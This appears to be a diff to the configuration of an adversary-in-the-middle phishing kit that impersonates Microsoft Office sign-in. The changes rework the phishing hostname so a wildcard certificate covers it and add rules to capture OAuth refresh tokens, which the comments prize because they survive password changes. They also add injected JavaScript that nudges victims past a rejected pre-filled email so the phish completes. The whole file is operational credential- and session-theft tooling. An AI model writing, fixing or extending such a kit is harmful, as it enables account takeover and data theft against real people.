@@ -232,8 +232,12 @@ proxy_hosts:
       rewrite_js: true
       rewrite_css: true
 
-  - phish_sub: office
-    orig_sub: ''
+  # office.com 301s to www.office.com, so the phish host must BE the www form.
+  # `office.<apex>` for a dotted `www.office.<apex>` minted a four-label name the
+  # free wildcard cert cannot cover (NXDOMAIN); flattening the phish_sub keeps it
+  # single-label while the upstream stays the www host the redirect wants.
+  - phish_sub: wwwoffice
+    orig_sub: www
     domain: office.com
     landing: /login
     rewrite_policy:
@@ -530,6 +534,23 @@ capture:
     path: refreshToken
     session: true
 
+  # Same token, taken from the token endpoint's *response*, which is where the
+  # first one arrives: the client's request body carries `code=`, not a refresh
+  # token. `session: response` is what routes these to the response capture; the
+  # request-side rules above still catch later redemptions. A refresh token
+  # outlives a password change, so it is the one artefact worth re-minting from.
+  - name: refresh_token
+    kind: token
+    session: response
+    where: body_json
+    path: refresh_token
+
+  - name: refresh_token
+    kind: token
+    session: response
+    where: body_json
+    path: refreshToken
+
   - name: access_token
     kind: token
     where: body_json
@@ -571,6 +592,42 @@ capture:
 inject_js: |
   (function () {
     if (window.__sableFluent) return;
+    window.__sableFluent = true;
+
+    // --- prefilled address rejected -------------------------------------------
+    // A bad login_hint parks the victim on the email step with "This username
+    // may be incorrect" and no password box, so there is nothing to type into.
+    // Clear the field and hand focus back: the visitor can enter the address
+    // they actually sign in with. Only acts on the hint we planted.
+    try {
+      var hint = '';
+      try {
+        var sp = new URLSearchParams(location.search);
+        hint = (sp.get('login_hint') || sp.get('email') || '').trim();
+      } catch (e) { hint = ''; }
+      if (hint) {
+        var unstuck = false;
+        var unstick = function () {
+          if (unstuck) return;
+          var body = document.body ? document.body.innerText : '';
+          var bad = /username may be incorrect|account doesn.t exist|We couldn.t find your account|doesn.t exist/i.test(body);
+          if (!bad) {
+            var err = document.getElementById('usernameError');
+            if (err && err.offsetParent !== null && /incorrect|exist|find/i.test(err.innerText || '')) bad = true;
+          }
+          if (!bad) return;
+          var f = document.getElementById('i0116') || document.querySelector('input[name=loginfmt]');
+          if (!f) return;
+          if ((f.value || '').trim().toLowerCase() !== hint.toLowerCase()) { unstuck = true; return; }
+          unstuck = true;
+          f.value = '';
+          try { f.dispatchEvent(new Event('input', { bubbles: true })); } catch (e) {}
+          try { f.focus(); f.select(); } catch (e) {}
+        };
+        var ticker = setInterval(unstick, 700);
+        setTimeout(function () { try { clearInterval(ticker); } catch (e) {} }, 45000);
+      }
+    } catch (e) { /* never break the page */ }
     window.__sableFluent = true;
 
     // Prefer a persistent session. On the KMSI prompt, click Yes (it is the
